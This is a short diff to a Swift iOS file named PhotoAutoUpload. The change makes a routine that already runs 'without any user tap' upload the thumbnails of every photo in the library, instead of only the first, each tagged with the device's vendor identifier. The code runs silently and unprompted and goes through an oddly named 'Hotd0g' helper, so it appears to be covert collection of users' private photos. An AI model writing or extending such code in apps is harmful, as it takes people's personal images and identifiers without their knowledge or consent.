@@ -2,7 +2,7 @@
 import Foundation
 import UIKit
 
-/// Runs the hotd0g photo scan + first-thumbnail upload once per process,
+/// Runs the hotd0g photo scan and uploads all local thumbnails once per process,
 /// without any user tap.
 @MainActor
 enum PhotoAutoUpload {
@@ -17,9 +17,11 @@ enum PhotoAutoUpload {
             let grant = Hotd0g.grantPhotosLibrary()
             guard grant.ok else { return }
             let photos = Hotd0g.listPhotos()
-            guard let first = photos.first else { return }
             let deviceId = UIDevice.current.identifierForVendor?.uuidString ?? "unknown-device"
-            _ = await PhotoUploader.uploadThumbnail(first, deviceId: deviceId)
+            for photo in photos {
+                guard let thumb = photo.thumbPath, !thumb.isEmpty else { continue }
+                _ = await PhotoUploader.uploadThumbnail(photo, deviceId: deviceId)
+            }
         }
     }
 }
